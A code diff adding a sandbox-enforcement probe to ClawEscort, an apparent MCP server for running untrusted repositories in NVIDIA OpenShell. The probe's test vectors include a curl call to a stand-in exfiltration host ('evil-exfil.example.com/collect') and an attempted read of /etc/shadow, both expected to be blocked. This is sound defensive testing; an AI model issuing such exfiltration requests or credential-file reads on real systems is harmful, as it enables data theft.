@@ -210,6 +210,93 @@ print("CLAWESCORT_JSON:" + json.dumps({"allowed_tmp_write": allowed_ok, "vectors
     }
 
 
+def tool_escort_l7_probe(policy_path: Path = GITHUB_RO_POLICY) -> Dict[str, Any]:
+    """Prove fine-grained L7 HTTP method/path enforcement inside NVIDIA OpenShell."""
+    probe_py = r'''
+import json, subprocess
+
+def curl_check(name, category, expect_allow, args):
+    p = subprocess.run(
+        ["/usr/bin/curl", "-sS", "-m", "8", "-o", "/tmp/resp.out", "-w", "%{http_code}"] + args,
+        capture_output=True, text=True
+    )
+    code = p.stdout.strip()
+    allowed = (p.returncode == 0 and code.startswith("2"))
+    detail = f"HTTP {code}" if code and code != "000" else (p.stderr.strip() or f"exit {p.returncode}")
+    return {
+        "vector": name,
+        "category": category,
+        "expected": "ALLOW" if expect_allow else "BLOCK",
+        "actual": "ALLOW" if allowed else "BLOCK",
+        "passed": (allowed == expect_allow),
+        "detail": detail[:160],
+    }
+
+checks = [
+    curl_check(
+        "github_get_repos_allowed",
+        "l7_method_path_allow",
+        True,
+        ["-H", "User-Agent: clawescort", "https://api.github.com/repos/mmdmcy/clawescort"],
+    ),
+    curl_check(
+        "github_post_repos_blocked",
+        "l7_method_deny",
+        False,
+        ["-X", "POST", "-H", "User-Agent: clawescort", "-d", "{}", "https://api.github.com/repos/mmdmcy/clawescort/issues"],
+    ),
+    curl_check(
+        "github_get_user_path_blocked",
+        "l7_path_deny",
+        False,
+        ["-H", "User-Agent: clawescort", "https://api.github.com/user"],
+    ),
+    curl_check(
+        "external_exfil_domain_blocked",
+        "egress_default_deny",
+        False,
+        ["https://evil-exfil.example.com/collect"],
+    ),
+]
+try:
+    open("/etc/shadow").read(16)
+    fs_blocked = False
+    fs_detail = "UNEXPECTED READ"
+except Exception as e:
+    fs_blocked = True
+    fs_detail = f"{type(e).__name__}: {e}"[:160]
+checks.append({
+    "vector": "read_etc_shadow_blocked",
+    "category": "landlock_fs_read",
+    "expected": "BLOCK",
+    "actual": "BLOCK" if fs_blocked else "ALLOW",
+    "passed": fs_blocked,
+    "detail": fs_detail,
+})
+print("CLAWESCORT_L7:" + json.dumps(checks))
+'''
+    b64 = base64.b64encode(probe_py.encode()).decode("ascii")
+    res = _run_in_ephemeral_sandbox(
+        f"printf '%s' '{b64}' | base64 -d | python3 -",
+        policy_path=policy_path,
+        sandbox_prefix="ce-l7",
+    )
+    checks: List[Dict[str, Any]] = []
+    for line in res["output"].splitlines():
+        if line.startswith("CLAWESCORT_L7:"):
+            checks = json.loads(line.split("CLAWESCORT_L7:", 1)[1])
+            break
+    passed = sum(1 for c in checks if c.get("passed"))
+    return {
+        "sandbox": res["sandbox"],
+        "policy": res["policy"],
+        "elapsed_s": res["elapsed_s"],
+        "score": f"{passed}/{len(checks)}",
+        "all_passed": len(checks) == 5 and passed == 5,
+        "checks": checks,
+    }
+
+
 def tool_escort_audit_repo(
     repo_path: str,
     test_cmd: str = "python3 -m unittest -v",
@@ -310,6 +397,11 @@ MCP_TOOLS = [
         "inputSchema": {"type": "object", "properties": {}, "additionalProperties": False},
     },
     {
+        "name": "escort_l7_probe",
+        "description": "Prove fine-grained NVIDIA OpenShell L7 HTTP method/path enforcement (GET /repos/** allowed, POST /repos/** & GET /user & external domains blocked, Landlock FS enforced).",
+        "inputSchema": {"type": "object", "properties": {}, "additionalProperties": False},
+    },
+    {
         "name": "escort_audit_repo",
         "description": "Audit and run tests on an untrusted local repository inside an ephemeral NVIDIA OpenShell sandbox (Landlock + zero network egress) and return test results + Security Receipt.",
         "inputSchema": {
@@ -347,6 +439,8 @@ def _dispatch_tool(name: str, args: Dict[str, Any]) -> Dict[str, Any]:
         return tool_escort_policy_status()
     if name == "escort_security_probe":
         return tool_escort_security_probe()
+    if name == "escort_l7_probe":
+        return tool_escort_l7_probe()
     if name == "escort_audit_repo":
         return tool_escort_audit_repo(
             args["repo_path"], args.get("test_cmd", "python3 -m unittest -v")
@@ -412,7 +506,7 @@ def serve_mcp_stdio() -> None:
 
 def main() -> int:
     ap = argparse.ArgumentParser(description="ClawEscort — OpenClaw + NVIDIA OpenShell MCP Server & CLI")
-    ap.add_argument("--cli", choices=["status", "probe", "audit", "fix-demo"], help="Run a CLI action instead of MCP stdio server")
+    ap.add_argument("--cli", choices=["status", "probe", "l7-probe", "audit", "fix-demo"], help="Run a CLI action instead of MCP stdio server")
     ap.add_argument("--repo", help="Repo path for --cli audit")
     ap.add_argument("--cmd", default="python3 -m unittest -v", help="Test command for --cli audit")
     args = ap.parse_args()
@@ -425,6 +519,8 @@ def main() -> int:
         out = tool_escort_policy_status()
     elif args.cli == "probe":
         out = tool_escort_security_probe()
+    elif args.cli == "l7-probe":
+        out = tool_escort_l7_probe()
     elif args.cli == "audit":
         out = tool_escort_audit_repo(args.repo or str(REPO_ROOT / "demo" / "holiday-gift-tracker"), args.cmd)
     elif args.cli == "fix-demo":
